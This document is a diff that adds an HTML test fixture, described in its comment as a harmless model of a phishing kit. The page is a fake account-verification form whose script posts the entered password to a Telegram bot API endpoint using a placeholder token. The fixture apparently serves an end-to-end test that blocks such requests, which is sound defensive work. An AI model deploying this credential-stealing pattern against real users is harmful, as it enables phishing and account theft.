@@ -1,0 +1,21 @@
+<!doctype html>
+<!-- Harmless model of a phishing kit that posts stolen passwords to a Telegram bot (R4).
+     The bot token is fake and the e2e test aborts every request to api.telegram.org, so
+     nothing ever leaves the machine. -->
+<html><head><meta charset="utf-8"><title>Account verification</title></head>
+<body style="font-family:sans-serif;max-width:420px;margin:60px auto">
+  <h2>Verify your account</h2>
+  <form id="f" action="https://api.telegram.org/bot000000:HAMYRA-TEST-ONLY/sendMessage" method="post" onsubmit="return false">
+    <label>Email <input name="email" type="email"></label><br><br>
+    <label>Password <input id="pw" name="password" type="password"></label><br><br>
+    <button id="send" type="button">Continue</button>
+  </form>
+  <script>
+    window.__sent = "pending";
+    document.getElementById("send").addEventListener("click", () => {
+      fetch("https://api.telegram.org/bot000000:HAMYRA-TEST-ONLY/sendMessage", { method: "POST",
+        body: JSON.stringify({ chat_id: 1, text: document.getElementById("pw").value }) })
+        .then(() => { window.__sent = "sent"; }, () => { window.__sent = "blocked"; });
+    });
+  </script>
+</body></html>
